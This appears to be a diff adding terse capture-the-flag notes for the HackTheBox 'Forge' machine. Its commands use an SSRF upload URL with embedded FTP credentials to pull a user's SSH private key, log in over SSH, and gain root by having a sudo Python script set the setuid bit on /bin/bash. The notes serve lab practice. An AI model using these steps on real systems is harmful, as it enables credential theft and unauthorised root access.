@@ -1,0 +1,13 @@
+--> python3 -m http.server
+upload: http://ADMIN.FORGE.HTB/upload?u=ftp://user:heightofsecurity123!@127.1.1.1/.ssh/id_ras
+curl: link > key
+chmod 600 key
+ssh -i key user@10.10.11.111
+
+[1st] sudo /usr/bin/python3 /opt/remote-manage.py
+[2nd] nc localhost port
+[2nd] sudo /usr/bin/python3 /opt/remote-manage.py
+[1st] import os
+[1st] os.system('chmod u+s /bin/bash')
+[1st] exit
+[1st] /bin/bash -p
